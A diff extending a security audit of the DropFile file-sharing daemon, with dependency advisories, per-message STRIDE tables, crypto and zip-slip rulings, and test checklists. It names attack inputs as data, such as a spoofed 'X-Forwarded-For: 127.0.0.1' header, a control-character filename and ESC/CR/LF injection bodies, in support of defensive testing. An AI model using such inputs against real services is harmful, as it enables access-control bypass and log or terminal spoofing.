+- **CWE:**
+  - CWE-772 (missing release of a resource), for the leak;
+  - CWE-407 (inefficient algorithmic complexity), for the normalization;
+  - CWE-444 (HTTP request smuggling), for the proxy cases.
+- **Status:** confirmed by version; not reproduced.
+- **Fix direction:** upgrade Tomcat to 11.0.30. Spring Boot 4.1.3 (see 14.2) still manages 11.0.27, so set the `tomcat.version` property as well.
+
+#### 14.2 [low] Other dependencies are behind their fixed releases; none of those advisories applies
+
+| Library (bundled) | Advisories | Applies to DropFile? | Fixed in |
+|---|---|---|---|
+| Spring Boot 4.1.0 | CVE-2026-59414 (critical; trailing-slash matching in `EndpointRequest` and `PathRequest`), CVE-2026-59411 (Cloud Foundry actuator) | No: the daemon uses neither the Actuator request matchers nor Cloud Foundry. | 4.1.3 |
+| Spring Framework 7.0.8 | 17 advisories: CVE-2026-47883 to -47893, CVE-2026-59280 to -59283, CVE-2026-59313, CVE-2026-59314 | No. They concern XsltView, SSE, WebFlux, SpEL, `EscapedErrors`, response splitting through `ContentDisposition` and list growth in data binding; none touches form or multipart parsing. Quickshare does build `Content-Disposition` with `ContentDisposition`, but Tomcat replaces control characters in header values, so the header cannot be split. | 7.0.9 |
+| Spring Security 7.1.0 | CVE-2026-41707 (DPoP), CVE-2026-47877 (XSS in the authorization-server consent page), CVE-2026-59276 (Digest and remember-me timing), CVE-2026-47841 (WebAuthn with distributed sessions), CVE-2026-59270 (LDAP), CVE-2026-59273 (SpEL injection in 7.1.0–7.1.2; reported by a single source) | No. The daemon uses only its own filters in a `SecurityFilterChain`, with no authentication mechanism and no SpEL built from requests. | 7.1.3 |
+| jackson-core 2.21.4 and 3.1.4 | CVE-2026-142547 (CPU exhaustion through hash collisions of long property names) | Limited. Unauthenticated JSON is capped at 128 KiB and parsed into records with `FAIL_ON_UNKNOWN_PROPERTIES`, so the first unknown name ends the parse. Inside the tunnel, only trusted peers send JSON. | 2.21.10 and 3.1.10 |
+| Logback 1.5.34 | CVE-2026-13006 (code execution through a crafted configuration file) | No: it needs write access to the configuration of the user's own installation. | 1.5.37 |
+| zip4j 2.11.5 | CVE-2026-149241 (symlinks during extraction); an oss-security post of 2026-12-07 reports seven further issues without CVE ids | No for CVE-2026-149241: DropFile never extracts archives. The seven issues were not identified (see "Not covered"). | none yet |
+| commons-io 2.22.0, picocli 4.7.7, ZXing 3.5.3 | none found | | |
+
+The bundled versions already include the fixes for CVE-2026-68494 (jackson-core), CVE-2026-10532 (Logback), CVE-2023-22899 (zip4j) and CVE-2025-48924 (commons-lang3).
+
+- **Status:** confirmed by version, with applicability checked against the code.
+- **Fix direction:**
+  - Upgrade to Spring Boot 4.1.3.
+  - Check that it manages Spring Framework 7.0.9, Spring Security 7.1.3, jackson-core 2.21.10 and 3.1.10, and Logback 1.5.37, and override the versions that it does not.
+  - This is normal maintenance; none of it is urgent for DropFile.
+
+## STRIDE per message type (second pass)
+
+Two attacker models:
+
+- **Outsider:** anyone who can reach the port, the LAN or a quickshare link without a trust relation. This includes an attacker on the network path who does not hold the access key; an attacker who does hold it is accepted by design.
+- **Malicious peer:** a peer that the user paired with, so it holds a trust relation and session keys, and that acts against the user.
+
+Repudiation does not apply to any message: DropFile keeps no audit log and makes no non-repudiation claim. The R rows below say so only once.
+
+### `POST /s/h`: handshake request
+
+The request carries `accessKeyId`, an encrypted `payload` (`requestId`, `clientSalt`, `publicKeyRSA`, `publicKeyDH`), a `nonce` and a `signature`.
+
+| | Outsider | Malicious peer |
+|---|---|---|
+| Spoofing | Needs the access key. The payload is AEAD-encrypted under a key derived from it, with the key id as AAD, and the RSA signature proves possession of the new key pair. An unknown or used key gets a 404. | Same as an outsider: a new pairing needs a new access key. |
+| Tampering | AEAD and the signature fail on any change. | Same. |
+| Repudiation | Not applicable (see above). | Not applicable. |
+| Information disclosure | The key id is the SHA-256 of a 60-bit key, so a recorded request allows an offline search of 2^60 hashes. A recovered key is useless once consumed or expired, and the payload carries only salts and public keys. | Same. |
+| Denial of service | The key is consumed before decryption (known), so an on-path attacker can burn it by blocking the request. The fuse (accepted). 8.1 works on this path too. | Same. |
+| Elevation of privilege | None found. | None found. |
+
+### `/s/h`: handshake response
+
+The response carries an encrypted `payload` (`requestId`, node keys signed by the node identity, `serverSalt`, `publicKeyRSA`, `publicKeyDH`), a `nonce` and a `signature`.
+
+| | Outsider | Malicious peer |
+|---|---|---|
+| Spoofing | Only a holder of the access key can produce a response that decrypts under the server-direction key. The node keys are signed by the node identity and bound to the handshake (1.1). A relayed response is accepted by design. Whoever answers at the connect address can spoof CLI output through parser errors (10.1). | Same. |
+| Tampering | AEAD and signatures. | Same. |
+| Information disclosure | Public keys and salts only. The tunnel keys come from X25519 and never travel. | Same. |
+| Denial of service | `HandshakeClient` reads at most 8 KiB within 30 s, requires status 200 and does not follow redirects. | Same. |
+| Elevation of privilege | None found. | None found. |
+
+### `POST /s/h/s`: session renewal
+
+The request carries `fingerprint`, a `payload` (`requestId`, `clientSalt`, `publicKeyDH`, `timestamp`) and a `signature`. The response carries `fingerprint`, a signed `payload` (`requestId`, `serverSalt`, `publicKeyDH`) and its `signature`.
+
+| | Outsider | Malicious peer |
+|---|---|---|
+| Spoofing | Must be signed by the RSA key stored for the fingerprint; otherwise the answer is a 404. | Can renew only its own session. Sessions are keyed by fingerprint, so a session id chosen by the client cannot reach another peer's session. |
+| Tampering | Signatures in both directions, with domain-separation labels. | Same. |
+| Information disclosure | The fingerprint, salts and X25519 public keys travel in clear; they are public values. A fresh X25519 key per session gives forward secrecy between sessions. | Same. |
+| Denial of service | The payload is parsed before the signature check, but within the 128 KiB cap (known). The fuse. | Frequent renewals cost an RSA signature and an X25519 agreement each and hold handshake permits: fuse class (accepted). |
+| Elevation of privilege | None found. | None found. |
+
+### `POST /s/h/r`: readiness
+
+The request carries `fingerprint`, a signed `payload` (`requestId`, `timestamp`) and its `signature`. The response carries a signed `requestId`.
+
+| | Outsider | Malicious peer |
+|---|---|---|
+| Spoofing | Trusted keys sign both directions, and the response is bound to the request id. | Can make the daemon send readiness requests to LAN addresses (accepted). |
+| Tampering | Signatures. | Same. |
+| Information disclosure | No secrets. | Same. |
+| Denial of service | The fuse. | The fuse. |
+| Elevation of privilege | None found. | None found. |
+
+### `POST /s/t`: tunnel request
+
+The request carries `fingerprint`, a `nonce` and an AEAD `payload` (`requestId`, `command`, `configuration`, `timestamp`).
+
+| | Outsider | Malicious peer |
+|---|---|---|
+| Spoofing | Needs the session key of that fingerprint, with the fingerprint and direction in the AAD. Otherwise the answer is a 404, after an AEAD check that costs little. | Can speak only as itself. |
+| Tampering | AEAD. | Same. |
+| Information disclosure | The command and its arguments are encrypted. The fingerprint, sizes and timing are visible, so file sizes can be estimated from the traffic. | Sees only what is shared with it. |
+| Denial of service | The fuse. 8.1 works on this path too. | The replay map grows (6.2, accepted). Chunk and compression work stays within the server chunk limits (128 KiB to 4 MiB) and the 20 tunnel permits. |
+| Elevation of privilege | Unknown command names are rejected (`CommandHandlerExecutor.java:59`). | Handlers check the share id, the position and the size, and the chunk handler validates the shared file again (3.2, fixed). No path to files outside the shares was found. |
+
+### `/s/t`: tunnel response
+
+The response is the request id as a prefix, followed by a gzip stream wrapped in AEAD.
+
+| | Outsider | Malicious peer |
+|---|---|---|
+| Spoofing | AEAD with the other direction's key, and the request id is compared in constant time (`HttpTunnelClient.java:254`). | Can spoof CLI output and log lines through parser errors (10.1). |
+| Tampering | AEAD. | Downloaded data is checked by the size of each chunk and the final SHA-256. |
+| Information disclosure | Sizes are visible. | Not applicable. |
+| Denial of service | An on-path attacker can drop or delay responses, as on any network. | Three copies of each response in memory (11.1). The gzip output is capped at 5 MiB, so a decompression bomb does not work. |
+| Elevation of privilege | None found. | None found. File names go through `sanitizeFilename`, and the destination path is checked. |
+
+### Multicast announcement (UDP 239.10.10.10:19180)
+
+The datagram carries `fingerprint`, a signed `payload` (`requestId`, `addresses`, `timestamp`) and its `signature`.
+
+| | Outsider | Malicious peer |
+|---|---|---|
+| Spoofing | Must be signed by the node identity of a trusted peer. Unknown fingerprints are ignored, and `DiscoveryPeerStoreGarbageCollector` removes them. | Can announce any addresses for itself (accepted: addresses are hints). |
+| Tampering | Signature. | Same. |
+| Information disclosure | The fingerprint, the Wi-Fi addresses and the port travel in clear (12.1). | Same. |
+| Denial of service | A datagram flood starves the carrier (6.1, accepted). The receive buffer is 1024 bytes, and replays are rejected. | Same. |
+| Elevation of privilege | None found. | None found. |
+
+### `GET /s/qs/{id}`: quickshare download
+
+| | Outsider (a trusted peer has no extra power here) |
+|---|---|
+| Spoofing | The 60-bit link id is a bearer credential. Secure mode adds a 96-bit generated password, sent separately. |
+| Tampering | Insecure mode is plain HTTP, and anyone on the path can change it; the README documents this. In secure mode, AES-256 with HMAC-SHA1-80 per entry (WinZip AE-2) detects changes to the content. The zip structure itself is not authenticated, so tampering breaks extraction instead of changing data. |
+| Information disclosure | Secure mode hides file names (the outer entry is named `inner.zip`) but not the archive size. The archive key comes from PBKDF2-HMAC-SHA1 with 1000 iterations and a 2-byte verifier, as the format fixes. A generated password is out of reach of an offline search; a short custom one is not, as the README warns. |
+| Denial of service | Folder archives (9.1). Single-use links burned by previews (accepted). The fuse. |
+| Elevation of privilege | Paths are validated again at download (3.4, fixed), and there is no write path. |
+
+## Cryptography checks (second pass)
+
+- **AEAD nonces (NIST SP 800-38D, section 8.3):**
+  - ChaCha20-Poly1305 keys are per session and per direction, and nonces are 96 random bits.
+  - The server accepts a session for 75 minutes (`DefaultTunnelDispatcher.java:42`); the client renews after 60 (`TunnelClientRefreshableSessionDecorator.java:29`).
+  - Even if 20 parallel requests completed every 15 ms, one key would encrypt about 6 million messages. That is far below the limit of 2^32 messages with random nonces, and the chance of a nonce collision stays about 2^-52.
+- **Key sizes (NIST SP 800-57 Part 1 Rev. 5):** RSA-2048 gives 112-bit security, which is acceptable through 2030. X25519 gives about 128 bits. HKDF-SHA256 uses labels from `CryptoDomainSeparationConstants` (SP 800-56C).
+- **Constant-time comparisons:**
+  - The request-id marker is compared in constant time.
+  - Signatures are verified through JCA.
+  - Access keys and quickshare ids are looked up as map keys; the access key by its SHA-256, so the lookup time reveals nothing usable.
+  - The token comparison is known and accepted in this file (see 6.2's area and "Checked without findings" below).
+- **Store file encryption:** one key and one constant AAD serve all encrypted files, with random nonces. This is obfuscation by design; no finding.
+- **zip4j AES, left unverified by the first pass:** the bytecode of the bundled 2.11.5 shows the following.
+  - AES-256 in the WinZip AE-2 format, which stores no CRC of the plaintext.
+  - A 16-byte salt from `SecureRandom`.
+  - PBKDF2-HMAC-SHA1 with 1000 iterations, and a 2-byte password verifier.
+  - HMAC-SHA1 truncated to 80 bits per entry.
+  - The password is encoded as UTF-8.
+
+  The generated 16-character password (96 bits) is out of reach of an offline search. A custom `--secret` with little entropy is not, which `README.md` already says. The format fixes the iteration count and the verifier, so DropFile cannot raise them.
+
+## Zip slip and zip bomb: ruling (second pass)
+
+- **Zip slip on the DropFile side: not possible.**
+  - Neither the daemon nor the CLI extracts archives. zip4j is used only to write them (`StreamingArchiveService`), so CVE-2026-149241 (zip4j extraction and symlinks) does not apply.
+  - Peer downloads are written under a name passed through `sanitizeFilename`, with `resolve`, `normalize` and `startsWith` checks.
+- **Zip slip for the recipient: possible with daemons on Linux and macOS**, through entry names that DropFile writes (9.2).
+- **Zip bomb: not applicable.**
+  - DropFile decompresses only gzip tunnel responses from trusted peers, and it caps the decompressed stream at 5 MiB (`HttpTunnelClient.java:166-187`).
+  - It never inflates zip data, and requests are not compressed.
+- **The cost of producing archives** is covered by 9.1.
+
+## Logging review (second pass)
+
+All log calls were searched for the daemon token, access keys, quickshare passwords and decrypted payloads.
+
+- The token is never logged. `TokenService` checks its length and UUID format without logging it.
+- Access keys appear only by their id, the SHA-256 (for example `HandshakeFacade.java:69`).
+- Quickshare archive passwords are not logged.
+- Decrypted tunnel payloads are not logged as such. Parser messages about them are (10.1), and those can carry pieces of the peer's own JSON. They go to the log file in the DropFile folder, which the user is expected to close (`README.md`, "Machines shared with other users").
+- Foreign strings reach log messages without escaping: see 10.1.
+
+## Thread safety, shutdown and restart (second pass)
+
+- **Singleton beans:** mutable fields are `volatile`, are guarded by `synchronized` (`MulticastProducer`, `MulticastListener`), or are concurrent collections and atomics (`TunnelClientRefreshableSessionDecorator`, `ReplyAttackGuard`, `GarbageCollectorFacade`). No race was found.
+- **Stores:**
+  - Every mutation runs under the write lock. The cache is reset after a mutation and filled again under the read lock. No lost update was found.
+  - A crash between writing the temporary file and the move leaves an orphan `Unconfirmed-*.dropfile` in `conf/` and the old file intact.
+- **Downloads:** in `ConcurrentTaskService` and `RetryExecutor`, cancellation waits for the tasks, so no thread outlives its download.
+- **Shutdown:**
+  - `spring.lifecycle.timeout-per-shutdown-phase=-1` (`application.properties:2`) makes `DefaultLifecycleProcessor` wait -1 ms, that is, not at all, so shutdown cuts transfers at once.
+  - Temporary download files are removed at the next start (`CleanupFileDownloadApplicationInitializationPhase`).
+  - No resource outlives the process.
+- **Restart:** each start creates a new token. In-memory access keys, links and sessions are lost by design. The replay warm-up blocks old `/s/h/s` requests (known).
+- **Idle shutdown:**
+  - An unauthenticated request in flight delays only the soft timeout (30 min); the hard timeout (twice that) still fires.
+  - Answers with a 404 do not count as activity, so an outsider cannot keep the daemon alive.
+
 ## Minor notes
 
 Not findings on their own, but worth fixing together with the related ones:
 
 - `SafePathResolverHelper.sanitizeFilename` does not reject Windows reserved names (`NUL`, `CON` and others), so such a download fails at the final move.
 - `sanitizeFilename` strips leading dots before it removes `\p{C}` characters, so a name such as `"\u0000.bashrc"` still becomes a hidden file. It stays inside the destination directory; traversal is still blocked.
+- `StreamingArchiveService.java:73`, `:97` and `:115` deliberately leave the archive streams open on error, so that no central directory is written for a broken stream. The `Deflater` inside keeps its native memory until the garbage collector runs its cleaner, so aborted downloads hold native memory a little longer. CWE-401; no practical effect was found. (second pass)
+- `ApiQuickShareFacade.java:152`: `quickshare ls` walks each shared folder on every call to compute its size. That took 2 s for 100,000 files on the test machine, on a virtual thread that shares the carrier (see 9.1). (second pass)
+- Orphan `Unconfirmed-*.dropfile` files left by a crash during a store write are not removed at startup (CWE-459). Their names are random, so they do not block writes. (second pass)
+- RSA-2048 identity keys fall below the recommended strength after 2030 (SP 800-57). The node identity is persistent, so plan a move to RSA-3072 or Ed25519 before then. (second pass)
 
 ## Missing negative tests
 
@@ -266,6 +728,15 @@ Current state:
 
 - [ ] `X-Forwarded-For: 127.0.0.1` from a non-loopback address gets 404 (2.2).
 
+## Tests that would pin the second-pass fixes
+
+- [ ] A form-encoded PUT, PATCH or DELETE body larger than the cap is cut off, with no `OutOfMemoryError` (8.1).
+- [ ] A multipart body larger than the cap is refused (8.1).
+- [ ] With one carrier, a folder archive of many files does not delay a concurrent request beyond a set bound (9.1).
+- [ ] On Linux, a file name with backslashes produces no entry name with `..` (9.2).
+- [ ] An error body with ESC, BEL, CR and LF is printed escaped by the CLI and logged escaped by the daemon (10.1).
+- [ ] A chunk response larger than the requested chunk plus the overhead is refused before decryption (11.1).
+
 ## Checked without findings
 
 Recorded so that these parts are not re-audited from scratch.
@@ -284,6 +755,8 @@ Recorded so that these parts are not re-audited from scratch.
   - No public routes besides Spring's built-in `/error` and `/logout`. Peer-plane errors and invalid tokens get 404.
   - The token comparison (`UUID.equals`) is not constant-time, but it compares two longs on a loopback-only endpoint with 122 random bits, so it cannot be exploited over the network.
   - The CLI `HttpClient` does not follow redirects. Request bodies are capped at 128 KB.
+  - (second pass) Tomcat replaces control characters in response header values with spaces (`Http11OutputBuffer.write(MessageBytes)`). `ContentDisposition` encodes the file name (RFC 5987), so a shared file's name cannot split a quickshare response.
+  - (second pass) The order and the path checks of the three DropFile filters were read again. 8.1 is about a filter that runs before them, not about a flaw in them.
 - **Stores and files:**
   - `update`, `insert` and `save(key, fn)` run under one write lock, so single-use quickshare is atomic at the store level.
   - The `CacheableFileKeyValueStore` cache stays consistent. Hashing at `share add` runs under the write lock, but `validate` warms the cache, so peer reads are not blocked.
@@ -311,12 +784,44 @@ Recorded so that these parts are not re-audited from scratch.
   - `WatchdogInputStream` leaves no hanging threads, and `ThroughputMeter` keeps only 5 s of data.
   - Idle shutdown does not cut transfers: outgoing requests and response writes record activity.
   - On Java 25 (JEP 491), `synchronized` no longer pins virtual threads.
+  - (second pass) See "Thread safety, shutdown and restart" above for the second pass's own pass over singletons, stores, downloads, shutdown, restart and idle tracking.
+- **Handshake (second pass):**
+  - The client caps responses at 8 KiB and 30 s, requires status 200 and follows no redirects.
+  - The key derived from the access key uses a fast KDF. This does not matter: the key is single-use with a 10-minute TTL, and the key id already allows the same offline search (see the STRIDE table for `/s/h`).
+- **Multicast (second pass):** the signature and the trust relation are checked before anything is stored, replays are rejected, and the receive buffer is 1024 bytes.
 
 ## Not covered by this audit
 
-- **Dynamic checks.** Nothing was built or run, so these need a measurement: 1.2 (how often it cascades), 2.2, 4.3 (how long a slow reader holds a permit), 4.4 (the heap effect of the window), 5.3, 6.1 and 6.2.
-- **Dependencies.** Spring Boot and Tomcat, Jackson, zip4j, picocli and asciitable were not checked against CVE databases. The zip4j AES parameters were not verified.
-- **Release and Docker.** Only searched for `umask` and `chmod`. Not reviewed: `release/windows/*`, the Dockerfile and compose files, the Docker CLI wrapper, the installers.
-- **`specs/`** was not compared with the code.
+- **Dynamic checks.** These still need a measurement: 1.2 (how often it cascades), 2.2, 4.3 (how long a slow reader holds a permit), 4.4 (the heap effect of the window), 5.3, 6.1 and 6.2.
+- **Dependencies.** The first pass did not check them; the second pass did (Area 14), except: SnakeYAML 2.6, ANTLR 4.5.1, StringTemplate 4.0.8, AspectJ weaver 1.9.25.1 and log4j-api 2.25.4 were not checked against advisories, and the seven zip4j issues reported on oss-security on 2026-12-07 were not identified. The zip4j AES parameters, unverified by the first pass, were verified by the second (see "Cryptography checks").
+- **Release and Docker.** The first pass only searched for `umask` and `chmod`. The second pass read the Dockerfile, compose files and the daemon launchers' JVM options (13.1, 13.2), but not: `release/windows/*` beyond those options, the Docker CLI wrapper, and the installers in `release/portable/installer`.
+- **`specs/`** was not compared with the code by either pass.
 - **Read only in part:** `InetLocalAddressService`, `FileCompressionPolicyHelper`, `ExecutionProfiling`, the purge in `TunnelTrafficMonitor`, the multicast announcement sender, `LiveExecutionStrategy`, CLI utilities, and most CLI commands not named in the findings.
 - **Tests.** Mostly only the method names were read.
+- **Not reproduced by the second pass:**
+  - an `OutOfMemoryError` in a platform thread (8.1, 13.1);
+  - three concurrent folder downloads running out of memory (9.1);
+  - the Linux end-to-end path of 9.2;
+  - the tunnel path of 10.1;
+  - the parallel case of 11.1;
+  - the Tomcat advisories of 14.1.
+- **Measurement conditions (second pass).** The 9.1 measurements used a reader on the same Windows machine. The stall over a real network, or on Linux, was not measured.
+- **Platforms.** Both passes ran on Windows 11. Linux, macOS and Termux were not tested, except through the earlier Docker reproductions noted in 3.2, 3.4 and 5.1.
+
+## Sources
+
+The second pass's dependency findings (Area 14) rely on these advisories and release notes. The identifiers were not independently re-verified beyond this lookup.
+
+- [Apache Tomcat 11 security advisories](https://tomcat.apache.org/security-11.html)
+- [CVE-2026-59414 (Spring Boot)](https://spring.io/security/cve-2026-59414/)
+- [CVE-2026-47841 (Spring Security)](https://spring.io/security/cve-2026-47841/)
+- [Spring Framework 7.0.9 release notes](https://github.com/spring-projects/spring-framework/releases/tag/v7.0.9)
+- [Spring Boot vulnerabilities by version](https://www.osseva.io/blog/spring-boot-vulnerabilities-by-version)
+- [Spring Security vulnerabilities by version](https://www.osseva.io/blog/spring-security-vulnerabilities-by-version)
+- [CVE-2026-59273 (Spring Security, SpEL injection)](https://blog.ostorlab.co/spring-security-spel-injection-rce-cve-2026-59273.html)
+- [CVE-2026-142547 (jackson-core)](https://flawdb.com/CVE-2026-142547)
+- [CVE-2026-68494 (jackson-core)](https://www.sentinelone.com/vulnerability-database/cve-2026-68494/)
+- [Logback news](https://logback.qos.ch/news.html)
+- [CVE-2026-149241 (zip4j)](https://mvnrepository.com/vulnerabilities/CVE-2026-149241)
+- [oss-security post of 2026-12-07 (zip4j)](https://openwall.com/lists/oss-security/2026/12/07/2)
+- [commons-lang3 advisories](https://cve.now/packages/maven/org.apache.commons:commons-lang3)
